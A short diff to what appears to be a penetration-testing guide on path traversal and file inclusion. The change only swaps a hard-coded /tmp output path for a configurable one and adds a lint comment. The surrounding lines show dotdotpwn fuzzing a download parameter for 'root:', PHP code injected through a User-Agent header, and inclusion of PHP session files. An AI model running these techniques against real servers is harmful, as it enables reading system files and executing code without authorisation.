@@ -171,7 +171,7 @@ ffuf -u "https://target.example.com/download?file=FUZZ" \
 dotdotpwn -m http-url \
   -u "https://target.example.com/download?file=TRAVERSAL" \
   -k "root:" \
-  -o /tmp/dotdotpwn-results.txt \
+  -o "${TMPDIR:-/tmp}"/dotdotpwn-results.txt \
   -d 8 -t 200
 
 # Burp Intruder approach:
@@ -212,6 +212,7 @@ curl -s -A "<?php phpinfo(); ?>" \
 
 # Session file inclusion
 # Write PHP code into session via another parameter
+# no-tmp: ok - actual target PHP session path example
 # Then include: /tmp/sess_<PHPSESSID>
 ```
 
